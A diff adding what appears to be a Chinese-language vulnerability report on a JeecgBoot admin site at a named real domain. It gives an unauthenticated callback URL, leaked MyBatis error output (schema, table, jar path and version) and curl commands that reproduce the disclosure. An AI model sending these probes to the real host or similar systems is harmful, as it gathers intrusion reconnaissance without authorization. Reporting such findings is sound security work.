@@ -1,0 +1,33 @@
+## 入口
+- https://admin.dkfvtg.cn/jeecgboot/advert/index/apiCallBack?state=<任意值>
+- Shiro 配置把 /advert/index/** 放进了 anon 白名单（零凭据可达）
+- 真实前缀 /jeecgboot 取自 /_app.config.js 的 VITE_GLOB_API_URL
+
+## 实测回显（摘录）
+- `### Error querying database. Cause: org.apache.ibatis.exceptions.PersistenceException`
+- `### The error may involve defaultParameterMap`
+- `### SQL: SELECT * FROM ad_log_ WHERE id = ?`
+- `### Cause: ... Table 'advert.ad_log_' doesn't exist`（schema = advert）
+- 异常栈中出现 `/usr/local/advert/jeecg-system-start-3.9.3.jar`（部署绝对路径 + 版本确认）
+- 出现 Mapper XML 的 classpath 资源路径（advert 模块 Mapper 定位）
+
+## 复现
+```bash
+H='https://admin.dkfvtg.cn'; P='/jeecgboot'
+curl -sk --noproxy '*' -D - "$H$P/advert/index/apiCallBack?state=1" -o callBack.html
+grep -nE "ad_log_|advert\.|jeecg-system-start|Mapper|SELECT" callBack.html | head -40
+
+# 对照发
+curl -sk --noproxy '*' -o /dev/null -w '[rand] %{http_code} %{size_download}\n' "$H$P/advert/index/qaRnd1"
+curl -sk --noproxy '*' -o /dev/null -w '[bad]  %{http_code} %{size_download}\n' "$H$P/advert/index/apiCallBack?state=a_b"
+```
+
+## 判定标准
+1. 200 + 文本/HTML 堆栈，含 MyBatis “### SQL/### Cause” 段；
+2. 能读出具体 schema、表名、jar 路径至少一项；
+3. 随机 action 为 404/126B、非法 state 为本地“非法参数”，排除“所有请求都回异常页”。
+
+## 边界
+- 本条只证明信息泄露（版本/路径/表结构），未验证 SQL 注入可写或可读；
+- state 未被用于 302 跳转（无 Location），排除开放重定向；
+- 若网关统一返回 401 “token为空!”，说明该实例的 advert 未在 anon 白名单内，勿硬打。
